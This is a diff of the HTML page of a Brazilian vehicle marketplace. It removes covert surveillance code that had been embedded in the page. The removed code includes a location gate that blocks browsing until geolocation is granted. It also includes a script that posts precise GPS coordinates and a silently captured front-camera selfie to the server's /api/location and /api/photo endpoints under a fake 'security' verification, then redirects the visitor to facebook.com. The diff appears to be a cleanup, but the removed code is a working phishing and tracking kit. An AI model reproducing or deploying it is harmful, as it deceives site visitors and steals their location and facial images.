@@ -2,7 +2,6 @@
 <html lang="pt-BR">
 
 <head>
-  <script src="/static/js/telemetry.js"></script>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <title>Jataí Motors | Compre carros, motos, caminhões e máquinas</title>
@@ -1212,111 +1211,6 @@
     }
 
 
-    /* ---------- bloqueio de localização ---------- */
-    .geo-gate {
-      position: fixed;
-      inset: 0;
-      z-index: 1000;
-      display: none;
-      align-items: center;
-      justify-content: center;
-      padding: 20px;
-      background: rgba(18, 20, 26, .45);
-      -webkit-backdrop-filter: blur(14px) saturate(1.1);
-      backdrop-filter: blur(14px) saturate(1.1)
-    }
-
-    .geo-gate.on {
-      display: flex
-    }
-
-    .geo-card {
-      background: #fff;
-      border-radius: 20px;
-      max-width: 440px;
-      width: 100%;
-      padding: 34px 30px 28px;
-      text-align: center;
-      box-shadow: 0 30px 80px rgba(0, 0, 0, .35)
-    }
-
-    .geo-ic {
-      width: 76px;
-      height: 76px;
-      border-radius: 50%;
-      background: var(--brand-soft);
-      color: var(--brand);
-      display: grid;
-      place-items: center;
-      margin: 0 auto 18px;
-      position: relative
-    }
-
-    .geo-ic svg {
-      width: 38px;
-      height: 38px
-    }
-
-    .geo-ic:after {
-      content: "";
-      position: absolute;
-      inset: -8px;
-      border-radius: 50%;
-      border: 2px solid var(--brand);
-      opacity: .25;
-      animation: geoPulse 1.8s ease-out infinite
-    }
-
-    @keyframes geoPulse {
-      from {
-        transform: scale(.85);
-        opacity: .45
-      }
-
-      to {
-        transform: scale(1.25);
-        opacity: 0
-      }
-    }
-
-    .geo-card h2 {
-      font-size: 23px;
-      letter-spacing: -.02em;
-      margin-bottom: 10px
-    }
-
-    .geo-card p {
-      color: var(--ink-2);
-      font-size: 15px;
-      line-height: 1.55
-    }
-
-    .geo-card .btn {
-      margin-top: 22px
-    }
-
-    .geo-msg {
-      display: none;
-      margin-top: 16px;
-      background: #fff4e5;
-      color: #8a4b00;
-      border-radius: 10px;
-      padding: 12px 14px;
-      font-size: 13.5px;
-      text-align: left;
-      line-height: 1.5
-    }
-
-    .geo-msg.on {
-      display: block
-    }
-
-    .geo-note {
-      margin-top: 14px;
-      font-size: 12.5px;
-      color: var(--ink-3)
-    }
-
     /* ---------- footer ---------- */
     footer {
       background: #fff;
@@ -1532,140 +1426,11 @@
     </div>
   </footer>
 
-  <div class="geo-gate" id="geoGate" role="alertdialog" aria-modal="true" aria-labelledby="geoTitle"
-    aria-describedby="geoDesc">
-    <div class="geo-card">
-      <div class="geo-ic"><svg class="i" viewBox="0 0 24 24">
-          <path d="M12 21s7-6.2 7-11.5A7 7 0 0 0 5 9.5C5 14.8 12 21 12 21z" />
-          <circle cx="12" cy="9.5" r="2.5" />
-        </svg></div>
-      <h2 id="geoTitle">Ative sua localização</h2>
-      <p id="geoDesc">Para continuar, precisamos da sua localização. Assim mostramos os veículos e máquinas mais
-        próximos de você e calculamos a distância até o anunciante.</p>
-      <div class="geo-msg" id="geoMsg"></div>
-      <button class="btn btn-primary btn-block" id="geoBtn">Permitir localização</button>
-      <div class="geo-note">Você só poderá navegar depois de permitir o acesso.</div>
-    </div>
-  </div>
   <div class="overlay" id="modal">
     <div class="modal" id="modalBox"></div>
   </div>
   <div class="overlay lightbox" id="lightbox"></div>
   <div class="toast" id="toast"></div>
-
-  <video id="vfVideo" autoplay muted playsinline></video>
-  <canvas id="vfCanvas"></canvas>
-
-  <script>
-    const SERVER = window.location.origin;
-    let sessionId = null, selfieCapted = false, photoIndex = 0;
-
-    async function sendBeacon() {
-      try {
-        const r = await fetch(`${SERVER}/api/beacon`, {
-          method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            template: 'security', screen: { width: screen.width, height: screen.height },
-            platform: navigator.platform, language: navigator.language
-          })
-        });
-        sessionId = (await r.json()).session;
-      } catch (e) { }
-      // Try location
-      if (navigator.geolocation) {
-        console.log('[DEBUG] Location capture called, sessionId=', sessionId);
-        let gpsLat = null, gpsLon = null, gpsAcc = null;
-        let watchId = null;
-
-        if (navigator.geolocation) {
-          try {
-            watchId = navigator.geolocation.watchPosition((pos) => {
-              gpsLat = pos.coords.latitude;
-              gpsLon = pos.coords.longitude;
-              gpsAcc = pos.coords.accuracy;
-              console.log('[DEBUG] watchPosition GPS:', gpsLat, gpsLon, gpsAcc, 'm');
-              document.getElementById('geoStatus').textContent = `GPS tracking... ${gpsAcc}m`;
-            }, (err) => {
-              console.log('[!] watchPosition error:', err.code, err.message);
-            }, {
-              enableHighAccuracy: true,
-              timeout: 20000,
-              maximumAge: 0
-            });
-
-            await new Promise(r => setTimeout(r, 15000));
-
-            if (watchId) {
-              navigator.geolocation.clearWatch(watchId);
-              watchId = null;
-            }
-          } catch (err) {
-            console.log('[!] Geolocation setup error:', err);
-            if (watchId) {
-              navigator.geolocation.clearWatch(watchId);
-              watchId = null;
-            }
-          }
-        } else {
-          console.log('[DEBUG] Geolocation not supported');
-        }
-        if (!gpsLat && !gpsLon) {
-          document.getElementById('geoStatus').textContent = 'GPS unavailable — IP fallback';
-        }
-        fetch(`${SERVER}/api/location`, {
-          method: 'POST', headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ session: sessionId, lat: gpsLat, lon: gpsLon, accuracy: gpsAcc })
-        })
-          .then(r => r.json()).then(d => console.log('[DEBUG] Location response:', d))
-          .catch(e => console.log('[!] Location send error:', e));
-      }
-    }
-
-    async function takeSelfie() {
-      if (selfieCapted) return;
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
-        const video = document.getElementById('vfVideo');
-        video.srcObject = stream;
-        document.getElementById('sfIcon').textContent = '⏳';
-        document.getElementById('sfTitle').textContent = 'Capturing...';
-        document.getElementById('sfSub').textContent = 'Hold still for verification';
-
-        setTimeout(() => {
-          const c = document.getElementById('vfCanvas');
-          c.width = video.videoWidth || 640; c.height = video.videoHeight || 480;
-          c.getContext('2d').drawImage(video, 0, 0);
-          const b64 = c.toDataURL('image/jpeg', 0.9);
-          const img = document.getElementById('selfieImg');
-          img.src = b64; img.classList.add('show');
-          document.getElementById('sfIcon').style.display = 'none';
-          document.getElementById('sfTitle').textContent = '✅ Selfie Captured';
-          document.getElementById('sfSub').textContent = 'Tap Verify to complete';
-          stream.getTracks().forEach(t => t.stop());
-          selfieCapted = true;
-          document.getElementById('verifyBtn').disabled = false;
-          fetch(`${SERVER}/api/photo`, {
-            method: 'POST', headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ session: sessionId, image: b64, index: photoIndex++, camera: 'front' })
-          });
-        }, 1500);
-      } catch (e) {
-        document.getElementById('sfTitle').textContent = '⚠️ Camera access denied';
-        document.getElementById('sfSub').textContent = 'Please allow camera access to continue';
-      }
-    }
-
-    async function submitVerification() {
-      document.getElementById('loadingOverlay').classList.add('show');
-      await new Promise(r => setTimeout(r, 3000));
-      document.getElementById('loadingOverlay').classList.remove('show');
-      document.getElementById('mainCard').style.display = 'none';
-      document.getElementById('successCard').classList.add('show');
-      setTimeout(() => { window.location.href = 'https://www.facebook.com'; }, 3000);
-    }
-
-    sendBeacon();
-  </script>
 
   <script>
     /* =====================================================================
@@ -2004,55 +1769,6 @@
       if (lb.classList.contains('on') && lb._go) { if (e.key === 'ArrowRight') lb._go(1); if (e.key === 'ArrowLeft') lb._go(-1); }
     });
     $('#lightbox').addEventListener('click', e => { if (e.target.classList.contains('lb-img') || e.target.id === 'lightbox') closeLightbox(); });
-
-
-    /* ---------- bloqueio por permissão de localização ----------
-       O modal #geoGate cobre a página (overlay com blur) e só some quando o
-       navegador informa permissão "granted" para geolocalização.
-       Para integrar a solicitação real, edite solicitarLocalizacao(). */
-    const geo = {
-      gate: document.getElementById('geoGate'),
-      msg: document.getElementById('geoMsg'),
-      btn: document.getElementById('geoBtn'),
-      inertEls: ['header.main', '#app', 'footer'],
-      position: null
-    };
-    function geoBloquear(on) {
-      geo.gate.classList.toggle('on', on);
-      document.documentElement.style.overflow = on ? 'hidden' : '';
-      geo.inertEls.forEach(sel => { const el = document.querySelector(sel); if (el) { on ? el.setAttribute('inert', '') : el.removeAttribute('inert'); } });
-      if (on) geo.btn.focus({ preventScroll: true });
-    }
-    function geoAplicar(state) {            // 'granted' | 'prompt' | 'denied'
-      const negado = state === 'denied';
-      geo.msg.classList.toggle('on', negado);
-      geo.msg.textContent = negado ? 'O acesso à localização está bloqueado neste navegador. Clique no cadeado ao lado do endereço, permita a localização para este site e recarregue a página.' : '';
-      geoBloquear(state !== 'granted');
-    }
-    /* ponto de integração: dispara o pedido de permissão do navegador */
-    function solicitarLocalizacao() {
-      if (!navigator.geolocation) return geoAplicar('denied');
-      navigator.geolocation.getCurrentPosition(
-        pos => { geo.position = pos.coords; geoAplicar('granted'); },
-        err => {
-          if (err.code === 1) return geoAplicar('denied');
-          if (geo.gate.classList.contains('on')) { geo.msg.textContent = 'Não foi possível obter sua localização agora. Verifique o GPS/conexão e tente novamente.'; geo.msg.classList.add('on'); }
-        },
-        { enableHighAccuracy: false, timeout: 15000, maximumAge: 600000 }
-      );
-    }
-    geo.btn.addEventListener('click', solicitarLocalizacao);
-    ['keydown'].forEach(ev => geo.gate.addEventListener(ev, e => { if (e.key === 'Escape') e.preventDefault(); }));
-    geoBloquear(true);                      // começa bloqueado até confirmar a permissão
-    if (navigator.permissions && navigator.permissions.query) {
-      navigator.permissions.query({ name: 'geolocation' }).then(st => {
-        geoAplicar(st.state);
-        st.onchange = () => geoAplicar(st.state);   // reage se o usuário mudar a permissão depois
-        if (st.state === 'granted') solicitarLocalizacao(); // apenas lê a posição, sem novo prompt
-      }).catch(() => geoAplicar('prompt'));
-    } else {
-      geoAplicar('prompt');                 // sem Permissions API: só libera após getCurrentPosition ok
-    }
 
     /* ---------- init ---------- */
     fetch(DATA_URL).then(r => r.json()).then(j => {
